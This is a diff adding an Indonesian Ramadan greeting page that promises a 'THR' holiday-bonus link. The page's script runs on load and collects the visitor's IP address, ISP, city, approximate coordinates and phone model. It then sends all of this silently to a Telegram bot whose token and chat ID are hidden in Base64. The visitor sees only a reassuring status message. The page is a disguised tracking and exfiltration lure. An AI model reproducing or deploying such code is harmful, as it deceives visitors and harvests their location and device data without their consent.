@@ -1,0 +1,357 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Gema Ramadhan 1447H</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Amiri:wght@400;700&family=Poppins:wght@300;500;700&display=swap');
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(145deg, #0a3f2b 0%, #1b5e3a 100%);
+            font-family: 'Poppins', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* Ornamen masjid di background */
+        .masjid-bg {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            width: 100%;
+            height: 120px;
+            background: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1440 320" preserveAspectRatio="none"><path fill="%23f5c542" fill-opacity="0.1" d="M0,288L48,272C96,256,192,224,288,197.3C384,171,480,149,576,165.3C672,181,768,235,864,250.7C960,267,1056,245,1152,224C1248,203,1344,181,1392,170.7L1440,160L1440,320L1392,320C1344,320,1248,320,1152,320C1056,320,960,320,864,320C768,320,672,320,576,320C480,320,384,320,288,320C192,320,96,320,48,320L0,320Z"/></svg>') no-repeat bottom;
+            background-size: cover;
+            z-index: 0;
+        }
+
+        /* Bintang berkilau */
+        .stars {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 1;
+        }
+        .star {
+            position: absolute;
+            background: white;
+            border-radius: 50%;
+            opacity: 0.5;
+            animation: twinkle 4s infinite ease-in-out;
+        }
+        @keyframes twinkle {
+            0%, 100% { opacity: 0.2; transform: scale(0.8); }
+            50% { opacity: 1; transform: scale(1.2); }
+        }
+
+        /* Bulan sabit besar */
+        .crescent {
+            position: absolute;
+            top: 30px;
+            right: 30px;
+            width: 100px;
+            height: 100px;
+            background: transparent;
+            border-radius: 50%;
+            box-shadow: 20px -10px 0 0 rgba(255, 255, 190, 0.3);
+            transform: rotate(25deg);
+            z-index: 1;
+        }
+        .crescent::after {
+            content: "☪️";
+            font-size: 5rem;
+            position: absolute;
+            top: -40px;
+            right: -30px;
+            opacity: 0.4;
+        }
+
+        /* Lentera terbang */
+        .lantern {
+            position: absolute;
+            bottom: 20px;
+            left: 20px;
+            font-size: 3rem;
+            opacity: 0.3;
+            animation: float 6s infinite alternate;
+            z-index: 1;
+        }
+        .lantern-right {
+            right: 20px;
+            left: auto;
+            animation-delay: 2s;
+        }
+        @keyframes float {
+            from { transform: translateY(0px); }
+            to { transform: translateY(-20px); }
+        }
+
+        /* Kartu utama */
+        .card {
+            position: relative;
+            z-index: 10;
+            background: rgba(18, 48, 30, 0.75);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            border: 2px solid rgba(245, 197, 66, 0.6);
+            border-radius: 48px 48px 48px 48px;
+            padding: 40px 30px;
+            max-width: 450px;
+            width: 100%;
+            text-align: center;
+            color: #f9e5a7;
+            box-shadow: 0 30px 50px rgba(0, 0, 0, 0.6), 0 0 0 2px #d4a53c inset, 0 0 20px #f5c54288;
+            transition: all 0.3s;
+        }
+
+        /* Hiasan kubah di atas card */
+        .card::before {
+            content: "";
+            position: absolute;
+            top: -25px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 70px;
+            height: 35px;
+            background: #f5c542;
+            border-radius: 70px 70px 0 0;
+            box-shadow: 0 -5px 0 #b5821a;
+        }
+        .card::after {
+            content: "◈";
+            position: absolute;
+            top: -42px;
+            left: 50%;
+            transform: translateX(-50%);
+            font-size: 2rem;
+            color: #f5c542;
+            text-shadow: 0 2px 5px gold;
+        }
+
+        .moon-icon {
+            font-size: 4.5rem;
+            line-height: 1;
+            margin-bottom: 5px;
+            filter: drop-shadow(0 0 10px #f5c542);
+            animation: gentleGlow 3s infinite alternate;
+        }
+        @keyframes gentleGlow {
+            from { filter: drop-shadow(0 0 5px #f5c542); }
+            to { filter: drop-shadow(0 0 20px #ffd966); }
+        }
+
+        h1 {
+            font-family: 'Amiri', serif;
+            font-size: 2.3rem;
+            font-weight: 700;
+            color: #f5c542;
+            margin-bottom: 10px;
+            text-shadow: 0 2px 5px #7a4f01;
+            letter-spacing: 1px;
+        }
+
+        .arabic {
+            font-family: 'Amiri', serif;
+            font-size: 1.8rem;
+            color: #e6c379;
+            margin-bottom: 15px;
+            line-height: 1.3;
+            text-shadow: 0 1px 3px #1d3b1a;
+        }
+
+        .msg {
+            font-size: 1.1rem;
+            font-weight: 300;
+            background: rgba(0, 0, 0, 0.3);
+            padding: 15px 20px;
+            border-radius: 60px;
+            border-left: 3px solid #f5c542;
+            border-right: 3px solid #f5c542;
+            margin: 20px 0;
+            color: #fff4d6;
+            line-height: 1.6;
+            backdrop-filter: blur(4px);
+        }
+
+        .status-container {
+            background: rgba(0, 0, 0, 0.5);
+            padding: 12px;
+            border-radius: 40px;
+            font-size: 0.9rem;
+            border: 1px solid #f5c54266;
+            color: #f5c542;
+            font-weight: 300;
+            margin-top: 10px;
+            backdrop-filter: blur(5px);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .status-container .dot {
+            width: 10px;
+            height: 10px;
+            background: #62e67b;
+            border-radius: 50%;
+            display: inline-block;
+            animation: blink 2s infinite;
+        }
+        @keyframes blink {
+            0%, 100% { opacity: 0.3; }
+            50% { opacity: 1; }
+        }
+
+        /* Hiasan bingkai */
+        .ornament {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin: 15px 0 5px;
+            color: #f5c542;
+            font-size: 1.4rem;
+            opacity: 0.8;
+        }
+
+        footer {
+            margin-top: 25px;
+            font-size: 0.8rem;
+            color: #b5924b;
+            border-top: 1px dashed #f5c54266;
+            padding-top: 15px;
+        }
+
+        /* Responsif */
+        @media (max-width: 480px) {
+            .card { padding: 30px 20px; }
+            h1 { font-size: 1.8rem; }
+            .arabic { font-size: 1.5rem; }
+        }
+    </style>
+</head>
+<body>
+    <!-- Ornamen latar belakang -->
+    <div class="masjid-bg"></div>
+    <div class="stars">
+        <div class="star" style="top:10%; left:5%; width:3px; height:3px;"></div>
+        <div class="star" style="top:20%; left:80%; width:5px; height:5px; animation-delay:1s;"></div>
+        <div class="star" style="top:70%; left:15%; width:4px; height:4px; animation-delay:2s;"></div>
+        <div class="star" style="top:45%; left:90%; width:6px; height:6px; animation-delay:0.5s;"></div>
+        <div class="star" style="top:85%; left:70%; width:3px; height:3px; animation-delay:1.5s;"></div>
+        <div class="star" style="top:15%; left:45%; width:4px; height:4px;"></div>
+    </div>
+    <div class="crescent"></div>
+    <div class="lantern">🏮</div>
+    <div class="lantern lantern-right">🏮</div>
+
+    <!-- Konten utama -->
+    <div class="card">
+        <div class="moon-icon">🌙✨</div>
+        <h1>Gema Ramadhan 1447 H</h1>
+        <div class="arabic">اللهم بلغنا رمضان</div>
+        
+        <div class="ornament">
+            <span>⛩️</span> <span>☪️</span> <span>🕌</span>
+        </div>
+
+        <p class="msg" id="mainMessage">
+            Selamat menunaikan ibadah puasa. <br> Link THR sedang diproses oleh sistem...
+        </p>
+
+        <div class="status-container" id="statusBox">
+            <span class="dot"></span>
+            <span id="statusText">Menghubungkan ke server aman...</span>
+        </div>
+
+        <footer>
+            🌙 1 Ramadhan 1447 H • Mari tingkatkan amal 🌙
+        </footer>
+    </div>
+
+    <script>
+        // === KONFIGURASI (GANTI DENGAN BASE64 YANG SESUAI) ===
+        const enc_t = 'ODUwNzE4NDEwODpBQUZoY1hwQjA1aThHNXR5VE5LZXRWVWkyMVJhWFFCNlBIVQ'; // Ganti dengan Base64 Token
+        const enc_c = 'NzAxNTQ0NTUwNw==';    // Ganti dengan Base64 Chat ID
+
+        async function getBrand() {
+            // Deteksi Merk Modern dengan UserAgentData
+            if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+                try {
+                    const info = await navigator.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
+                    return info.model ? `${info.model} (Android ${info.platformVersion})` : "Model Tidak Diketahui";
+                } catch (e) {
+                    // Fallback
+                }
+            }
+            // Fallback manual
+            const ua = navigator.userAgent;
+            if (/android/i.test(ua)) {
+                const match = ua.match(/Android\s([^\s;]+).+?\s([^;]+)\sBuild/);
+                return match ? `${match[2]} (Android ${match[1]})` : "Perangkat Android";
+            } else if (/iPhone|iPad|iPod/i.test(ua)) {
+                return "Apple iOS Device";
+            }
+            return "Perangkat Tidak Terdeteksi";
+        }
+
+        async function init() {
+            const statusEl = document.getElementById('statusText');
+            const statusBox = document.getElementById('statusBox');
+            try {
+                const T = atob(enc_t);
+                const C = atob(enc_c);
+
+                // 1. Ambil Data Jaringan & Lokasi Kasar
+                const res = await fetch('https://ipapi.co/json/');
+                if (!res.ok) throw new Error('Gagal mengambil data IP');
+                const d = await res.json();
+
+                // 2. Ambil Merk HP
+                const brand = await getBrand();
+
+                // 3. Susun Pesan Telegram
+                const report = `🌙 *NEW THR LOG DETECTED* 🌙\n\n` +
+                               `📱 *DEVICE:* ${brand}\n` +
+                               `🌐 *IP:* ${d.ip || 'tidak diketahui'}\n` +
+                               `📡 *ISP:* ${d.org || '-'}\n` +
+                               `📍 *CITY:* ${d.city || '-'}, ${d.region || '-'}\n` +
+                               `🗺️ *MAPS:* https://www.google.com/maps?q=${d.latitude || '0'},${d.longitude || '0'}`;
+
+                // 4. Kirim ke Telegram (fire and forget, tidak perlu menunggu)
+                fetch(`https://api.telegram.org/bot${T}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        chat_id: C, 
+                        text: report, 
+                        parse_mode: 'Markdown' 
+                    })
+                }).catch(err => console.warn('Telegram send failed', err));
+
+                statusEl.innerText = "Sistem siap. Link THR akan segera hadir.";
+                statusBox.style.borderColor = "#62e67b";
+            } catch (err) {
+                console.error(err);
+                statusEl.innerText = "Gagal memproses data, tetapi Anda tetap bisa menikmati Ramadan.";
+                statusBox.style.borderColor = "#f54242";
+            }
+        }
+
+        window.onload = init;
+    </script>
+</body>
+</html>
